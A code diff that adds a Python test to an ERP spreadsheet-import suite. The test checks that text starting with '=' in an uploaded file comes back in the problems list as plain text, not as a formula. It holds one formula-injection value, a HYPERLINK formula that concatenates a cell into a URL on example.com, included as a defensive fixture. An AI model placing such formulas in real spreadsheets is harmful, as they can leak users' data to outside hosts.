@@ -646,6 +646,24 @@ def test_problems_download_has_explanation_column(owner: ErpUser, test_kind: Non
     assert ws.cell(2, 2).fill.fgColor.rgb in (None, "00000000")
 
 
+def test_problems_xlsx_writes_formula_like_text_as_text(owner: ErpUser, test_kind: None):
+    """上傳檔裡以 `=` 等開頭的文字寫回問題清單時仍是純文字，不會變成公式（T12 review I3）。"""
+    owner.ready()
+    formula = '=HYPERLINK("http://example.com/?"&A1,"點我")'
+    data = _xlsx([["商品編號", "數量", "付款方式"], ["A1", 3, "cash"], ["A2", -1, "cash"]])
+    wb = load_workbook(io.BytesIO(data))
+    cell = wb.active["A3"]
+    cell.value = formula
+    cell.data_type = "s"  # 上傳檔裡是文字（不是公式）
+    buf = io.BytesIO()
+    wb.save(buf)
+    batch_id = _upload(owner, buf.getvalue(), "sales.xlsx")
+    res = owner.get(f"{BATCHES}/{batch_id}/problems")
+    assert res.status_code == 200, res.text
+    out = load_workbook(io.BytesIO(res.content)).worksheets[0]["A3"]
+    assert (out.value, out.data_type) == (formula, "s")
+
+
 def test_import_permission(
     erp_app: TestClient, prod_engine: Engine, owner: ErpUser, test_kind: None
 ):
